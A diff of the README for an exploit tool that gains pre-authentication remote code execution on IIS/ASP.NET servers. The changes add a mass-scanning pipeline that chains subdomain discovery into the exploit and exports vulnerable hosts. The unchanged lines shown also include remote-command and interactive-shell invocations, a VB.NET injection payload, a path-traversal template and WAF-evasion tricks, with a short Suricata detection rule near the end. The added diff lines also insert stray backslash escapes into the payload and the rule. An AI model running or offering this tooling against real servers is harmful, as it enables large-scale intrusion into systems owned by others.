@@ -11,6 +11,7 @@
   <a href="#features">Features</a> •
   <a href="#installation">Installation</a> •
   <a href="#usage">Usage</a> •
+  <a href="#bulk-scanning">Bulk Scanning</a> •
   <a href="#how-it-works">How It Works</a> •
   <a href="#detection">Detection</a> •
   <a href="#disclaimer">Disclaimer</a>
@@ -41,6 +42,8 @@
 - **WinSxS path scanning** — Automatic enumeration of ASP.NET component paths
 - **WAF bypass techniques** — Unicode encoding, raw sockets, path variations
 - **Interactive shell** — Command execution when WAF permits
+- **Pipeline / bulk scanning** — subfinder + httpx compatible, multi-threaded
+- **Vulnerable target export** — Save only vulnerable hosts with `-o`
 - **Verbose output** — Detailed response analysis for verification
 - **JSON export** — Machine-readable results for automation
 
@@ -91,17 +94,46 @@ python3 iisniper.py -u https://target.com --body --raw --cmd "whoami"
 python3 iisniper.py -u https://target.com --body --raw --shell
 ```
 
+## Bulk Scanning
+
+IISniper supports mass scanning via stdin (compatible with subfinder + httpx pipelines).
+
+```bash
+# Basic pipeline
+subfinder -d example.com -silent | httpx -silent | python3 iisniper.py --pipeline --body --raw
+
+# Save only vulnerable targets
+subfinder -d example.com -silent | httpx -silent | python3 iisniper.py --pipeline --body --raw -o vuln.txt
+
+# Multi-threaded + IIS pre-filter
+cat urls.txt | python3 iisniper.py --pipeline --body --raw --threads 10 --iis-only -o vulnerable.txt
+
+# JSON output for automation
+cat urls.txt | python3 iisniper.py --pipeline --body --raw --json > results.jsonl
+```
+
+**Pipeline options:**
+
+| Flag | Description |
+|------|-------------|
+| `--pipeline` | Read URLs from stdin |
+| `-o` / `--output FILE` | Save vulnerable targets to file |
+| `--threads N` | Number of concurrent threads (default: 5) |
+| `--iis-only` | Skip non-IIS targets (checks Server header) |
+| `--json` | Output results as JSON lines |
+
 ### Options
 
 ```
-usage: iisniper.py [-h] -u URL [--timeout TIMEOUT] [--verify] [--json]
+usage: iisniper.py [-h] [-u URL] [--timeout TIMEOUT] [--verify] [--json]
                    [--depth DEPTH] [--scan] [--bypass] [-v] [--body] [--raw]
-                   [--cmd CMD] [--shell]
+                   [--cmd CMD] [--shell] [--pipeline] [--threads THREADS]
+                   [--iis-only] [-o OUTPUT]
 
 NemesIIS (CVE-2026-142748) — Pre-Auth RCE for IIS + ASP.NET Framework
 
 options:
-  -u, --url URL         Target base URL
+  -u, --url URL         Target base URL (or use --pipeline)
   --timeout TIMEOUT     Request timeout (default: 20)
   --verify              Verify TLS certificate
   --json                Output results as JSON
@@ -118,6 +150,10 @@ options:
   --winsxs-file FILE    Custom WinSxS candidates file
   --dry-run             Print requests without sending
   --nonce HEX           Fixed nonce for reproducibility
+  --pipeline            Read URLs from stdin (subfinder|httpx)
+  --threads N           Pipeline threads (default: 5)
+  --iis-only            Only scan IIS targets
+  -o, --output FILE     Save vulnerable targets to file (pipeline mode)
 ```
 
 ---
@@ -136,19 +172,19 @@ CVE-2026-142748 exploits a path traversal vulnerability in ASP.NET Framework app
 ### Payload Structure
 
 ```
-/(X(A))/{encoded-vb}/.../.../.../Windows/WinSxS/{dir}/default.aspx/{pad}/..?\..\..\..?x
+/(X(A))/{encoded-vb}/.../.../.../Windows/WinSxS/{dir}/default.aspx/{pad}/..?\\..\\..\\..?x
 ```
 
 ### Detection Payload (VB.NET)
 
 ```vb
-",1)
+\",1)
 #If P=0
 End Sub
 Shared Sub New
 Dim r=HttpContext.Current.Response
-r.Write("NEMESIIS-R")
-r.Write("CE:")
+r.Write(\"NEMESIIS-R\")
+r.Write(\"CE:\")
 r.Write(System.Environment.MachineName)
 r.Flush
 r.End
@@ -158,7 +194,7 @@ Sub R(__ctrl)
 #EndIf
 ```
 
-> **Note:** Quotation marks use U+201D (`"`) and line separators use U+2028 to evade WAF filters.
+> **Note:** Quotation marks use U+201D (`\"`) and line separators use U+2028 to evade WAF filters.
 
 ---
 
@@ -227,10 +263,10 @@ Use `--scan` to test all paths.
 
 ```
 # Suricata/Snort
-alert http any any -> any any (msg:"NemesIIS Exploit Attempt"; \
-  content:"/(X(A))/"; http_uri; \
-  content:"WinSxS"; http_uri; \
-  content:"aspnet_webadmin"; http_uri; \
+alert http any any -> any any (msg:\"NemesIIS Exploit Attempt\"; \\
+  content:\"/(X(A))/\"; http_uri; \\
+  content:\"WinSxS\"; http_uri; \\
+  content:\"aspnet_webadmin\"; http_uri; \\
   sid:2026142748; rev:1;)
 ```
 
